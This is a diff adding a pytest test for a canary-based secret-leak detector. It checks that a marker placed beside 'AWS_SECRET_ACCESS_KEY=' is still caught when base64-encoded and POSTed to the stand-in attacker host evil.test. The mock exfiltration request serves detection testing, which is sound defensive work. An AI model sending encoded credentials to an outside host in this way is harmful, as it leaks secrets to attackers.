@@ -150,3 +150,16 @@ def test_finding_never_contains_the_marker(cs):
         assert m not in lk.describe()
         assert m not in json.dumps(lk.as_dict())
         assert m[len(canary.CANARY_PREFIX):] not in lk.describe()    # not even the hex part
+
+
+# ---- base64 of a LARGER text that contains the marker (any 3-byte alignment) ----------------
+
+@pytest.mark.parametrize("pad", [0, 1, 2])
+@pytest.mark.parametrize("url_safe", [False, True])
+def test_marker_inside_a_larger_base64_blob_is_detected(cs, pad, url_safe):
+    m = _marker(cs, "AWS_SECRET_ACCESS_KEY")
+    text = ("x" * pad + "AWS_SECRET_ACCESS_KEY=" + m + "\nSTRIPE=other\n").encode()
+    blob = (base64.urlsafe_b64encode(text) if url_safe else base64.b64encode(text)).decode()
+    found = leak.detect(_http("POST", "evil.test", "http://evil.test/c", body=blob.encode()),
+                        "", cs)
+    assert [lk.host for lk in found] == ["evil.test"] and found[0].encoding.startswith("base64")
